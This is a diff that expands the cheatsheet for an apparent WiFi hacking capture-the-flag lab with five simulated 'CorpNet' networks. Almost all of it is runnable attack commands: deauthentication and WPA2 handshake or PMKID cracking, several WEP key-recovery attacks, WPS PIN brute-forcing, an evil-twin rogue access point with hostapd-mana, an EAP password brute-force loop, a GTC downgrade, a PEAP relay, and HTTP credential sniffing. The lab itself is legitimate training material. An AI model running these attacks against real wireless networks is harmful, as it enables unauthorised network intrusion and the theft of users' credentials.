@@ -2,17 +2,10 @@
   WiFi Hacking Lab — Quick Reference Cheatsheet
 =====================================================
 
-YOUR INTERFACES: wlan1 through wlan9 (9 interfaces)
-  - wlan1-wlan8 = manual use (aircrack, monitor mode, etc.)
-  - wlan9       = managed by NetworkManager (GUI WiFi icon)
+YOUR INTERFACES: wlan1 through wlan10 (10 interfaces)
+  - wlan1-wlan9  = manual use (aircrack, monitor mode, etc.)
+  - wlan10       = managed by NetworkManager (GUI WiFi icon)
   - AP and Client are in separate containers
-
-TARGET:
-  - SSID: CorpNet
-  - BSSID: dc:a6:32:f1:4e:b0
-  - Security: WPA2-PSK
-  - Channel: 6
-  - Gateway: 10.0.0.1
 
 REMOTE ACCESS:
   - SSH:  ssh root@172.30.0.100  (password: toor)
@@ -21,7 +14,49 @@ REMOTE ACCESS:
   - WiFi GUI: NetworkManager (system tray icon)
 
 =====================================================
-STEP-BY-STEP ATTACK GUIDE
+TARGETS
+=====================================================
+
+--- Network 1: WPA2-PSK (Beginner) ---
+  SSID: CorpNet
+  BSSID: dc:a6:32:f1:4e:b0
+  Security: WPA2-PSK
+  Channel: 6
+  Gateway: 10.0.0.1
+
+--- Network 2: WEP (Intermediate) ---
+  SSID: CorpNet-Legacy
+  BSSID: dc:a6:32:f1:4e:c1
+  Security: WEP (Open Auth)
+  Channel: 3
+  Gateway: 10.0.1.1
+
+--- Network 3: WPS (Intermediate) ---
+  SSID: CorpNet-IoT
+  BSSID: dc:a6:32:f1:4e:d2
+  Security: WPA2-PSK + WPS
+  Channel: 9
+  Gateway: 10.0.2.1
+  Hint: WPS PIN brute-force (reaver/bully)
+
+--- Network 4: WPA-Enterprise (Advanced) ---
+  SSID: CorpNet-Secure
+  BSSID: dc:a6:32:f1:4e:e3
+  Security: WPA-EAP (PEAP/MSCHAPv2)
+  Channel: 11
+  Gateway: 10.0.3.1
+  Hint: Evil-twin, EAP downgrade, brute-force, PEAP relay
+
+--- Network 5: EAP-TLS (Advanced) ---
+  SSID: CorpNet-CertAuth
+  BSSID: dc:a6:32:f1:4e:f4
+  Security: WPA-EAP (TLS)
+  Channel: 1
+  Gateway: 10.0.4.1
+  Hint: hostapd-wpe for EAP-TLS impersonation (client has no CA validation)
+
+=====================================================
+ATTACK 1: WPA2 HANDSHAKE CAPTURE + CRACK (CorpNet)
 =====================================================
 
 --- 1. RECON: List your interfaces ---
@@ -40,18 +75,15 @@ STEP-BY-STEP ATTACK GUIDE
   ip link set wlan1 up
 
 --- 3. SCAN FOR NETWORKS ---
-  airodump-ng wlan1mon        # (or wlan1 if manual)
+  airodump-ng wlan1        # (or wlan1mon if manual)
   # Note the BSSID & channel of CorpNet
 
 --- 4. CAPTURE HANDSHAKE (Deauth Attack) ---
-  # The client connects ONCE and stays connected.
-  # YOU must deauth it to force a reconnect & capture the handshake.
-
   # Terminal 1 — capture on target channel
-  airodump-ng -c 6 --bssid <AP_BSSID> -w /opt/loot/capture wlan1mon
+  airodump-ng -c 6 --bssid <AP_BSSID> -w /opt/loot/capture wlan1
 
   # Terminal 2 — deauth the client (it will auto-reconnect)
-  aireplay-ng -0 10 -a <AP_BSSID> wlan1mon
+  aireplay-ng -0 10 -a <AP_BSSID> wlan1
 
   # Wait for "WPA handshake: <BSSID>" in airodump-ng output
 
@@ -64,62 +96,54 @@ STEP-BY-STEP ATTACK GUIDE
   hashcat -m 22000 /opt/loot/hash.22000 /opt/wordlists/rockyou-top10k.txt
 
 --- 6. CONNECT TO THE NETWORK ---
-  # Switch interface back to managed mode
-  airmon-ng stop wlan1mon
-  # Or manually:
   ip link set wlan1 down
   iw dev wlan1 set type managed
   ip link set wlan1 up
-
-  # Connect with the cracked password
   wpa_supplicant -i wlan1 -c <(wpa_passphrase "CorpNet" "<CRACKED_PASS>") -B
   dhclient wlan1
 
-  # Or use NetworkManager GUI via RDP (click WiFi icon in system tray)
-
---- 7. SNIFF CREDENTIALS WITH WIRESHARK ---
-  # The client POSTs admin/admin to the router every 30s over HTTP
-  # Capture on another monitor interface or on managed after connecting:
-
-  # Option A: tcpdump (look for POST to /login)
+--- 7. SNIFF CREDENTIALS ---
   tcpdump -i wlan2 -A -s0 port 80 | grep -A5 "POST /login"
-
-  # Option B: tshark
   tshark -i wlan2 -Y "http.request.method == POST" -T fields \
     -e http.host -e http.request.uri -e urlencoded-form.value
 
-  # Option C: Wireshark GUI (via RDP desktop)
-  # Filter: http.request.method == "POST"
-  # Follow HTTP stream to see username=admin&password=admin
-
-  # Option D: Chromium browser (via RDP)
-  # Open http://10.0.0.1 after connecting to the network
-
 --- 8. ACCESS THE ROUTER ---
-  curl http://10.0.0.1/
-  # Login with the creds you sniffed: admin / admin
-  # Find the flag on the dashboard!
-
   curl -c /tmp/c -b /tmp/c -L -X POST \
     -d "username=admin&password=admin" http://10.0.0.1/login
   curl -b /tmp/c http://10.0.0.1/dashboard | grep FLAG
 
-  # Or open Chromium and browse to http://10.0.0.1
+=====================================================
+ATTACK 2: PMKID — CLIENT-LESS WPA2 ATTACK (CorpNet)
+=====================================================
+
+  # No deauth needed! Captures PMKID from AP's first EAPOL message.
+  # The AP has OKC enabled, making this attack possible.
+
+--- 1. CAPTURE PMKID ---
+  ip link set wlan1 down
+  iw dev wlan1 set type monitor
+  ip link set wlan1 up
+
+  hcxdumptool -i wlan1 -o /opt/loot/pmkid.pcapng \
+    --filterlist_ap="DC:A6:32:F1:4E:B0" --filtermode=2 --enable_status=1
+
+  # Wait 30-60 seconds, then Ctrl+C
+
+--- 2. CONVERT + CRACK ---
+  hcxpcapngtool -o /opt/loot/pmkid.22000 /opt/loot/pmkid.pcapng
+  hashcat -m 22000 /opt/loot/pmkid.22000 /opt/wordlists/rockyou-top10k.txt --force
 
 =====================================================
-WEP ATTACKS (CorpNet-Legacy)
+ATTACK 3: WEP ATTACKS (CorpNet-Legacy)
 =====================================================
 
 TARGET:
   - SSID: CorpNet-Legacy
   - BSSID: dc:a6:32:f1:4e:c1
-  - Security: WEP (Open Auth)
   - Channel: 3
   - Gateway: 10.0.1.1
-  - WEP Key: 33:44:55:22:11 (40-bit)
 
 --- 1. ARP REPLAY ATTACK (fastest IV generation) ---
-  # Put interface in monitor mode on channel 3
   ip link set wlan1 down
   iw dev wlan1 set type monitor
   ip link set wlan1 up
@@ -127,62 +151,204 @@ TARGET:
   # Capture IVs
   airodump-ng -c 3 --bssid dc:a6:32:f1:4e:c1 -w /opt/loot/wep_capture wlan1
 
-  # In another terminal — ARP replay to generate IVs
+  # ARP replay to generate IVs
   aireplay-ng -3 -b dc:a6:32:f1:4e:c1 wlan1
 
-  # Once you have ~20,000+ IVs, crack:
+  # Crack once ~20,000+ IVs collected
   aircrack-ng /opt/loot/wep_capture-01.cap
 
---- 2. FRAGMENTATION ATTACK (no client needed) ---
-  # Obtain a PRGA (keystream) via fragmentation
+--- 2. FRAGMENTATION ATTACK ---
   aireplay-ng -5 -b dc:a6:32:f1:4e:c1 wlan1
-
-  # Forge an ARP request using the PRGA
   packetforge-ng -0 -a dc:a6:32:f1:4e:c1 -h <YOUR_MAC> \
     -l 255.255.255.255 -k 10.0.1.1 -y fragment*.xor -w /opt/loot/forged_arp.cap
-
-  # Inject the forged ARP
   aireplay-ng -2 -r /opt/loot/forged_arp.cap wlan1
 
---- 3. CHOPCHOP ATTACK (alternative to fragmentation) ---
+--- 3. CHOPCHOP ATTACK ---
   aireplay-ng -4 -b dc:a6:32:f1:4e:c1 wlan1
 
-  # Then forge + inject as in fragmentation attack above
-
---- 4. CAFE LATTE ATTACK (client-side, no AP needed) ---
-  # Capture gratuitous ARP from client
-  aireplay-ng -6 -b dc:a6:32:f1:4e:c1 -h <CLIENT_MAC> wlan1
-
---- 5. INTERACTIVE / NO-CLIENT ATTACK ---
-  # Fake authentication first
-  aireplay-ng -1 0 -e CorpNet-Legacy -a dc:a6:32:f1:4e:c1 -h <YOUR_MAC> wlan1
-
-  # Then use fragmentation or chopchop to generate traffic
-
---- 6. KOREK CHOPCHOP (PTW variant) ---
-  # Same capture as ARP replay, but aircrack-ng uses PTW by default
-  # Just collect enough IVs and run:
-  aircrack-ng -K /opt/loot/wep_capture-01.cap   # Korek method
-  aircrack-ng /opt/loot/wep_capture-01.cap       # PTW method (default, faster)
-
---- 7. WEP KEY BRUTEFORCE ---
-  # If you have a capture with WEP data, try keys from a wordlist:
+--- 4. WEP KEY BRUTEFORCE ---
   python3 /opt/wep-bruteforce.py /opt/loot/wep_capture-01.cap /opt/wordlists/wep-keys.txt
 
-  # Or use aircrack-ng with a hex wordlist:
-  aircrack-ng -w /opt/wordlists/wep-keys.txt /opt/loot/wep_capture-01.cap
-
---- 8. CONNECT TO WEP NETWORK (after cracking) ---
+--- 5. CONNECT TO WEP NETWORK ---
   ip link set wlan1 down
   iw dev wlan1 set type managed
   ip link set wlan1 up
   iwconfig wlan1 essid "CorpNet-Legacy" key 3344-5522-11
   dhclient wlan1
-
-  # Access the router
   curl -c /tmp/c -b /tmp/c -L -X POST \
     -d "username=admin&password=admin" http://10.0.1.1/login
   curl -b /tmp/c http://10.0.1.1/dashboard | grep FLAG
+
+=====================================================
+ATTACK 4: WPS PIN BRUTE-FORCE (CorpNet-IoT)
+=====================================================
+
+  # WPS allows devices to connect using an 8-digit PIN.
+  # The PIN space is split (4+3 digits + checksum), making
+  # brute-force feasible (~11,000 attempts max).
+
+--- 1. MONITOR MODE ON CHANNEL 9 ---
+  ip link set wlan1 down
+  iw dev wlan1 set type monitor
+  ip link set wlan1 up
+
+--- 2. SCAN FOR WPS-ENABLED APs ---
+  wash -i wlan1
+  # Look for CorpNet-IoT with WPS Locked = No
+
+--- 3. BRUTE-FORCE WPS PIN ---
+  reaver -i wlan1 -b DC:A6:32:F1:4E:D2 -c 9 -vv --no-nacks
+  # Or with bully:
+  bully wlan1 -b DC:A6:32:F1:4E:D2 -c 9 -v 3
+
+  # Output: WPS PIN and WPA PSK
+
+--- 4. CONNECT ---
+  ip link set wlan1 down
+  iw dev wlan1 set type managed
+  ip link set wlan1 up
+  wpa_supplicant -i wlan1 -c <(wpa_passphrase "CorpNet-IoT" "<CRACKED_PSK>") -B
+  dhclient wlan1
+  curl -c /tmp/c -b /tmp/c -L -X POST \
+    -d "username=admin&password=admin" http://10.0.2.1/login
+  curl -b /tmp/c http://10.0.2.1/dashboard | grep FLAG
+
+=====================================================
+ATTACK 5: ENTERPRISE EVIL-TWIN (CorpNet-Secure)
+=====================================================
+
+  # The enterprise client doesn't validate the RADIUS server's CA cert.
+  # We create a rogue AP with the same SSID, deauth the client,
+  # and capture the MSCHAPv2 challenge/response when it reconnects.
+
+--- 1. GENERATE ROGUE CERTS ---
+  mkdir -p /tmp/rogue-certs
+  openssl req -new -x509 -keyout /tmp/rogue-certs/server.key \
+    -out /tmp/rogue-certs/server.pem -days 365 -nodes \
+    -subj "/CN=radius.corpnet.local"
+
+--- 2. CREATE ROGUE AP CONFIG ---
+  cat > /tmp/rogue-hostapd.conf <<EOF
+  interface=wlan1
+  driver=nl80211
+  ssid=CorpNet-Secure
+  channel=11
+  hw_mode=g
+  wpa=2
+  wpa_key_mgmt=WPA-EAP
+  rsn_pairwise=CCMP
+  ieee8021x=1
+  eap_server=1
+  eap_server_cert=/tmp/rogue-certs/server.pem
+  eap_server_key=/tmp/rogue-certs/server.key
+  mana_wpe=1
+  mana_eapol=/opt/loot/enterprise_eapol.log
+  EOF
+
+--- 3. LAUNCH ROGUE AP + DEAUTH ---
+  hostapd-mana /tmp/rogue-hostapd.conf &
+
+  # On another interface, deauth from real AP:
+  ip link set wlan2 down
+  iw dev wlan2 set type monitor
+  ip link set wlan2 up
+  aireplay-ng -0 10 -a DC:A6:32:F1:4E:E3 wlan2
+
+--- 4. CRACK CAPTURED MSCHAPv2 ---
+  # Extract challenge/response from mana output
+  # Crack with asleap:
+  asleap -C <challenge> -R <response> -W /opt/wordlists/enterprise-wordlist.txt
+
+  # Or with hashcat (mode 5500 = NetNTLMv1):
+  hashcat -m 5500 <hash_file> /opt/wordlists/enterprise-wordlist.txt
+
+--- 5. CONNECT WITH CAPTURED CREDS ---
+  cat > /tmp/wpa_enterprise.conf <<EOF
+  network={
+    ssid="CorpNet-Secure"
+    key_mgmt=WPA-EAP
+    eap=PEAP
+    identity="CORP\jsmith"
+    password="<CRACKED_PASSWORD>"
+    phase2="auth=MSCHAPV2"
+  }
+  EOF
+  wpa_supplicant -i wlan1 -c /tmp/wpa_enterprise.conf -B
+  dhclient wlan1
+
+=====================================================
+ATTACK 6: ENTERPRISE BRUTE-FORCE (CorpNet-Secure)
+=====================================================
+
+  # Directly brute-force EAP credentials against the real AP.
+  # No rogue AP needed — just try username/password combos.
+
+--- 1. USING AIR-HAMMER ---
+  air-hammer -i wlan1 -e "CorpNet-Secure" -u "CORP\jsmith" \
+    -P /opt/wordlists/enterprise-wordlist.txt
+
+--- 2. MANUAL LOOP WITH WPA_SUPPLICANT ---
+  # Try each password from the wordlist
+  for pass in $(cat /opt/wordlists/enterprise-wordlist.txt); do
+    cat > /tmp/eap_test.conf <<EOF
+    network={
+      ssid="CorpNet-Secure"
+      key_mgmt=WPA-EAP
+      eap=PEAP
+      identity="CORP\jsmith"
+      password="$pass"
+      phase2="auth=MSCHAPV2"
+    }
+  EOF
+    timeout 10 wpa_supplicant -i wlan1 -c /tmp/eap_test.conf 2>&1 | \
+      grep -q "EAP-SUCCESS" && echo "FOUND: $pass" && break
+    killall wpa_supplicant 2>/dev/null
+  done
+
+=====================================================
+ATTACK 7: EAP-GTC DOWNGRADE (CorpNet-Secure)
+=====================================================
+
+  # The client accepts GTC as an inner EAP method (misconfigured).
+  # Our rogue AP offers GTC instead of MSCHAPv2 inside the PEAP tunnel.
+  # The client sends its password in PLAINTEXT via GTC.
+
+--- 1. CREATE ROGUE AP WITH GTC ---
+  # Same as evil-twin but add:
+  #   mana_eap_type=gtc
+  # This tells hostapd-mana to offer GTC inside PEAP
+
+--- 2. DEAUTH + WAIT ---
+  # Same deauth procedure as evil-twin attack
+  # Client connects to rogue → accepts GTC → sends plaintext password!
+
+--- 3. READ CAPTURED PLAINTEXT ---
+  # Check hostapd-mana output for the GTC response
+  cat /opt/loot/gtc_mana_output.log | grep -i "GTC\|password"
+
+=====================================================
+ATTACK 8: PEAP RELAY (CorpNet-Secure) — Advanced
+=====================================================
+
+  # Relay the PEAP authentication between client and real AP.
+  # Requires 3 interfaces: monitor (deauth), rogue AP, relay.
+  # Uses wpa_sycophant to forward the inner EAP exchange.
+
+--- 1. SETUP ---
+  # wlan1 = monitor mode (deauth)
+  # wlan2 = rogue AP (hostapd-mana)
+  # wlan3 = relay client (wpa_sycophant → real AP)
+
+--- 2. LAUNCH ---
+  hostapd-mana /tmp/relay-hostapd.conf &
+  wpa_sycophant -i wlan3 -c /tmp/sycophant.conf &
+  aireplay-ng -0 10 -a DC:A6:32:F1:4E:E3 wlan1
+
+  # When client connects to rogue, sycophant relays auth to real AP
+
+--- 3. RESULT ---
+  # wlan3 gets authenticated to real AP using victim's credentials
+  dhclient wlan3
 
 =====================================================
 INTERFACE MODE SWITCHING
@@ -226,5 +392,17 @@ USEFUL COMMANDS
   tshark -i wlanX            # wireshark CLI
   nmcli dev wifi list        # scan WiFi via NetworkManager
   nmcli dev wifi connect CorpNet password <pass>  # connect via CLI
+  wash -i wlanX              # scan for WPS-enabled APs
+
+=====================================================
+TOOLS AVAILABLE
+=====================================================
+
+  WiFi:      aircrack-ng suite, hcxdumptool, hcxtools, reaver, mdk4
+  Enterprise: hostapd-mana, asleap, wpa_sycophant, air-hammer
+  Cracking:  hashcat, john, aircrack-ng
+  Analysis:  Wireshark, tshark, tcpdump, nmap
+  Network:   wpa_supplicant, hostapd, dnsmasq, macchanger
+  Misc:      curl, wget, tmux, python3
 
 =====================================================
